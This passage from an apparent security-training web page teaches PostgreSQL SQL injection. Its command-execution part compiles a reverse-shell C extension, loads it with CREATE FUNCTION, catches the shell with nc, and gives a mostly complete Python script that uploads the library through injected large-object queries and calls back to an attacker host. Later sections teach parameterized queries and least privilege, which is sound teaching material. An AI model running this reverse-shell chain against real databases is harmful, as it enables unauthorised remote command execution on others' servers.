+<p>Near the beginning of the file, you may notice the line <code>PG_MODULE_MAGIC</code>. To avoid issues due to incompatibilities, <code>PostgreSQL</code> will only allow you to load extensions which were compiled for the correct (major) version. In this case, the version of <code>PostgreSQL</code> that we are targeting is <code>13.9</code>.</p>
+<p>To compile this extension, we need to first install the <code>postgresql-server-dev</code> package for version <code>13</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install postgresql-server-dev-13
+</code></pre></div><p>Once it is installed, we can use <code>gcc</code> to compile it to a shared library object like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">gcc -I$(pg_config --includedir-server) -shared -fPIC -o pg_rev_shell.so pg_rev_shell.c
+</code></pre></div><p>The next step is to upload <code>pg_rev_shell.so</code> to the webserver. It doesn't matter how you do this (<code>COPY</code> or <code>Large Objects</code>), as long as you know the exact path it was uploaded to. Once it's been uploaded, we can run <code>CREATE FUNCTION</code> to load the <code>rev_shell</code> function from the library into the database and then call it to get a reverse shell.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# CREATE FUNCTION rev_shell(text, integer) RETURNS integer AS '/tmp/pg_rev_shell', 'rev_shell' LANGUAGE C STRICT;
+CREATE FUNCTION
+bluebird=# SELECT rev_shell('127.0.0.1', 443);
+server closed the connection unexpectedly
+        This probably means the server terminated abnormally
+        before or while processing the request.
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Even though the file is <code>pg_rev_shell.so</code>, the extension is dropped in the <code>PostgreSQL command</code>.</p>
+    </div>
+</div>
+<p>When you run the second SQL command, it is expected for the database to hang since it's waiting for the function (reverse shell) to finish. If you check your listener, you should receive a reverse shell as <code>postgres</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 443
+listening on [any] 443 ...
+connect to [127.0.0.1] from (UNKNOWN) [127.0.0.1] 45692
+whoami
+postgres
+exit
+</code></pre></div><p>After you're done running commands, make sure to clean up after yourself by dropping the function from the database, as well as any large objects you may have created (depending on how you uploaded the library):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# DROP FUNCTION rev_shell;
+DROP FUNCTION
+bluebird=# SELECT lo_unlink(58017);
+ lo_unlink 
+-----------
+         1
+(1 row)
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: If you'd prefer, you can use the <code>testing VM</code> for compilation, where <code>gcc</code> and <code>postgresql-server-dev-13</code> are already installed.</p>
+    </div>
+</div>
+<h4>Permissions</h4>
+<p>Not every user can create functions in PostgreSQL. To do so, a user must be either a <code>superuser</code>, or have the <code>CREATE</code> privilege granted on the <code>public</code> schema. Additionally, <code>C</code> must have been added as a <code>trusted</code> language, since it is untrusted by default for all (non-super) users.</p>
+<p>For reference check out the <a href="https://www.postgresql.org/docs/current/sql-grant.html" target="_blank" rel="noopener noreferrer">PSQL Documentation</a> and this answer on <a href="https://stackoverflow.com/questions/7014437/error-permission-denied-for-language-c" target="_blank" rel="noopener noreferrer">StackOverflow</a>.</p>
+<h4>Automation / Writing an Exploit</h4>
+<p>In some cases it may make sense to write an exploit script to <code>automate</code> the steps for you. Uploading a shared library via large objects and then invoking a function call can require many requests and submitting those all manually can get quite tedious, so this is a good scenario to write a script to do it for you.</p>
+<p>Here is a nearly completed script which automates (unauthenticated) command execution against BlueBird. Feel free to use it as a base for the exercise portion of this section.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#!/usr/bin/python3</span>
+
+<span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> random
+<span class="hljs-keyword">import</span> string
+<span class="hljs-keyword">from</span> urllib.parse <span class="hljs-keyword">import</span> quote_plus
+<span class="hljs-keyword">import</span> math
+
+<span class="hljs-comment"># Parameters for call to rev_shell</span>
+LHOST = <span class="hljs-string">"192.168.0.122"</span>
+LPORT = <span class="hljs-number">443</span>
+
+<span class="hljs-comment"># Generate a random string</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">randomString</span>(<span class="hljs-params">N</span>):
+    <span class="hljs-keyword">return</span> <span class="hljs-string">''</span>.<span class="hljs-title function_ invoke__">join</span>(random.<span class="hljs-title function_ invoke__">choices</span>(string.<span class="hljs-property">ascii_letters</span> + string.<span class="hljs-property">digits</span>, k=N))
+
+<span class="hljs-comment"># Inject a query</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">sqli</span>(<span class="hljs-params">q</span>):
+    <span class="hljs-comment"># <span class="hljs-doctag">TODO:</span> Use an SQL injection to run the query `q`</span>
+
+<span class="hljs-comment"># Read the compiled extension</span>
+<span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">"pg_rev_shell.so"</span>,<span class="hljs-string">"rb"</span>) <span class="hljs-keyword">as</span> f:
+    raw = f.<span class="hljs-title function_ invoke__">read</span>()
+
+<span class="hljs-comment"># Create a large object</span>
+loid = random.<span class="hljs-title function_ invoke__">randint</span>(<span class="hljs-number">50000</span>,<span class="hljs-number">60000</span>)
+sqli(<span class="hljs-string">f"SELECT lo_create(<span class="hljs-subst">{loid}</span>);"</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">f"[*] Created large object with ID: <span class="hljs-subst">{loid}</span>"</span>)
+
+<span class="hljs-comment"># Upload pg_rev_shell.so to large object</span>
+<span class="hljs-keyword">for</span> pageno <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(math.<span class="hljs-title function_ invoke__">ceil</span>(<span class="hljs-built_in">len</span>(raw)/<span class="hljs-number">2048</span>)):
+    page = raw[pageno*<span class="hljs-number">2048</span>:pageno*<span class="hljs-number">2048</span>+<span class="hljs-number">2048</span>]
+    <span class="hljs-built_in">print</span>(<span class="hljs-string">f"[*] Uploading Page: <span class="hljs-subst">{pageno}</span>, Length: <span class="hljs-subst">{<span class="hljs-built_in">len</span>(page)}</span>"</span>)
+    sqli(<span class="hljs-string">f"INSERT INTO pg_largeobject (loid, pageno, data) VALUES (<span class="hljs-subst">{loid}</span>, <span class="hljs-subst">{pageno}</span>, decode('<span class="hljs-subst">{page.<span class="hljs-built_in">hex</span>()}</span>','hex'));"</span>)
+
+<span class="hljs-comment"># Write large object to file and run reverse shell</span>
+query  = <span class="hljs-string">f"SELECT lo_export(<span class="hljs-subst">{loid}</span>, '/tmp/pg_rev_shell.so');"</span>
+query += <span class="hljs-string">f"SELECT lo_unlink(<span class="hljs-subst">{loid}</span>);"</span>
+query += <span class="hljs-string">"DROP FUNCTION IF EXISTS rev_shell;"</span>
+query += <span class="hljs-string">"CREATE FUNCTION rev_shell(text, integer) RETURNS integer AS '/tmp/pg_rev_shell', 'rev_shell' LANGUAGE C STRICT;"</span>
+query += <span class="hljs-string">f"SELECT rev_shell('<span class="hljs-subst">{LHOST}</span>', <span class="hljs-subst">{LPORT}</span>);"</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">f"[*] Writing pg_rev_shell.so to disk and triggering reverse shell (LHOST: <span class="hljs-subst">{LHOST}</span>, LPORT: <span class="hljs-subst">{LPORT}</span>)"</span>)
+sqli(query)
+</code></pre></div></div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Preventing SQL Injection Vulnerabilities<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-11-h2-1" class="anchored">Introduction</h2>
+<p>Throughout this module we identified many <code>SQL injection</code> vulnerabilities in <code>BlueBird</code> which is great for us as attackers, but means work for us as defenders. Let's take a look at what we can do to fix these vulnerabilities and prevent new ones in the future.</p>
+<h2 id="section-11-h2-2" class="anchored">Parameterized Queries</h2>
+<p>The best way to prevent <code>SQL injection</code> is to use <code>parameterized queries</code>. This requires developers to write the SQL query with placeholders for variables that are later passed as arguments to the database so that it can easily distinguish between the code and avoid injection vulnerabilities.</p>
+<p>The exact syntax for parameterized queries depends on the <code>database</code>, <code>programming language</code> and <code>library</code> you use. In the case of <code>BlueBird</code>, we are using <code>JdbcTemplate</code> with <code>PostgreSQL</code>. Let's take the <code>SQL injection</code> vulnerability in <code>/find-user</code> as an example. This is what the vulnerable code looks like as is:</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// IndexController.java (Lines 50-76)</span>
+
+<span class="hljs-meta">@GetMapping("/find-user")</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findUser</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String u, Model model, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+&lt;SNIP&gt;
+        <span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">"SELECT * FROM users WHERE username LIKE '%"</span> + u + <span class="hljs-string">"%'"</span>;
+        <span class="hljs-type">List</span>&lt;User&gt; <span class="hljs-variable">users</span> <span class="hljs-operator">=</span> jdbcTemplate.query(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+&lt;SNIP&gt;
+}
+</code></pre></div><p>And this is what the same code would like like when using parameterized queries:</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// IndexController.java (Lines 50-76)</span>
+
+<span class="hljs-meta">@GetMapping("/find-user")</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findUser</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String u, Model model, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+&lt;SNIP&gt;
+        <span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">"SELECT * FROM users WHERE username LIKE CONCAT('%', ?, '%')"</span>;
+        <span class="hljs-type">List</span>&lt;User&gt; <span class="hljs-variable">users</span> <span class="hljs-operator">=</span> jdbcTemplate.query(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]{u}, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+&lt;SNIP&gt;
+}
+</code></pre></div><p>Rather than using <code>u</code> when defining <code>sql</code>, we put a <code>?</code> in the query as a placeholder and then pass <code>new Object[] {u}</code> as an argument to <code>jdbcTemplate.query</code>.</p>
+<p>So now, we could try and run our PoC payload against the 'vulnerable' function once again (<code>'/**/and/**/1=1--</code>) and we should see that no results appear, indicating the vulnerability was fixed:</p>
+<p><img class="md-image" src="../../assets/media/d2/d22b7ca0589eafa6.webp" alt="User search results page with sidebar navigation. Search input contains SQL injection attempt /**/and/**/1=1--. Shows security trends like SQL Injection." width="1361" height="743" loading="lazy" decoding="async" data-full="../../assets/media/d2/d22b7ca0589eafa6.webp" data-caption="User search results page with sidebar navigation. Search input contains SQL injection attempt /**/and/**/1=1--. Shows security trends like SQL Injection."></p>
+<h2 id="section-11-h2-3" class="anchored">Principle of Least Privilege</h2>
+<p>In addition to using <code>parameterized queries</code>, we should make sure that the user connecting to the database doesn't have more permissions than needed (<a href="https://en.wikipedia.org/wiki/Principle_of_least_privilege" target="_blank" rel="noopener noreferrer">Principal of Least Privilege</a>). In <code>BlueBird</code>, all database connections are done as a super user which is completely unnecessary.</p>
+<h4>Large Objects</h4>
+<p>Since <code>PostgreSQL 9.0</code>, writing and reading large objects requires explicit permission. If we need to use <code>large objects</code>, then <code>SELECT/UPDATE</code> privileges should be granted accordingly as described in the <a href="https://www.postgresql.org/docs/current/lo-implementation.html" target="_blank" rel="noopener noreferrer">documentation</a>.</p>
+<h4>COPY</h4>
+<p>According to the <a href="https://www.postgresql.org/docs/current/sql-copy.html" target="_blank" rel="noopener noreferrer">documentation</a>, the <code>COPY</code> command can only be used by superusers or users with explicit permissions (<code>pg_read_server_files</code>, <code>pg_write_server_files</code>, <code>pg_execute_server_program</code>). If there is no reason for the database user to by reading/writing files, then there is no reason to grant these permissions and allow for additional attack vectors.</p>
+<h4>Extensions</h4>
+<p>Creating extensions requires <code>CREATE</code> access to the given database. If your database user only needs to <code>SELECT/INSERT/UPDATE</code> data, then you can easily drop <code>CREATE</code> access to prevent any attacks via loading extensions.</p>
+<h2 id="section-11-h2-4" class="anchored">Challenge</h2>
+<p>As an extra challenge, try to patch all the vulnerable functions that we identified and then re-run your exploits on them to ensure that they are no longer vulnerable.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Skills Assessment<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>You have been tasked with assessing <code>Pass2</code> for SQL injection vulnerabilities. As input you are given a snapshot of the <code>JAR</code> file (with environment variables removed).</p>
+<p>If you haven't already, please return to a previous section and download the JAR file <code>/opt/Pass2-1.0.3-SNAPSHOT.jar</code> from the first VM (which hosted <code>BlueBird</code>).</p>
+<p>Good luck, and have fun!</p>
+<p><img class="md-image" src="../../assets/media/14/14a092ef4b9e4d53.webp" alt="Pass2.Login page with fields for username and password. Includes &quot;Login&quot; button and links for &quot;Create Account&quot; and &quot;Reset Password.&quot;" width="1471" height="809" loading="lazy" decoding="async" data-full="../../assets/media/14/14a092ef4b9e4d53.webp" data-caption="Pass2.Login page with fields for username and password. Includes &quot;Login&quot; button and links for &quot;Create Account&quot; and &quot;Reset Password.&quot;"></p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">12 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to PostgreSQL</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Introduction</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Interacting with PostgreSQL</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Practice</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Decompiling Java Archives</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Introduction</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Fernflower</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">JD-GUI</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Searching for Strings</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">RegEx</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Grep</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Visual Studio Code</a></li><li><a href="#section-3-h2-4" data-toc-link="section-3-h2-4">Results</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Live-Debugging Java Applications</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Introduction</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Remote Debugging with Visual Studio Code</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Remote Debugging with Eclipse</a></li><li><a href="#section-4-h2-4" data-toc-link="section-4-h2-4">Conclusion</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Hunting for SQL Errors</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Enabling PostgreSQL Logging</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Common Character Bypasses</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Introduction</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Blind SQL Injection</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Union-Based SQL Injection</a></li><li><a href="#section-6-h2-4" data-toc-link="section-6-h2-4">Comparative Precomputation (Blind SQLi)</a></li><li><a href="#section-6-h2-5" data-toc-link="section-6-h2-5">Challenge</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Error-Based SQL Injection</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Introduction</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">A Closer Look at the SQL Injection in /forgot</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Exploiting the SQL Injection</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Second-Order SQL Injection</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Introduction</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Expanding on the SQL injection in /profile</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Exploiting Second-Order SQL Injection</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Reading and Writing Files</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Introduction</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Method 1: COPY</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Method 2: Large Objects</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Command Execution</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Introduction</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Method 1: COPY</a></li><li><a href="#section-10-h2-3" data-toc-link="section-10-h2-3">Method 2: PostgreSQL Extensions</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Preventing SQL Injection Vulnerabilities</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Introduction</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Parameterized Queries</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Principle of Least Privilege</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Challenge</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../advanced-deserialization-attacks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Advanced Deserialization Attacks</strong></a>
+  <a class="module-nav-link next" href="../advanced-xss-and-csrf-exploitation/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Advanced XSS and CSRF Exploitation</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
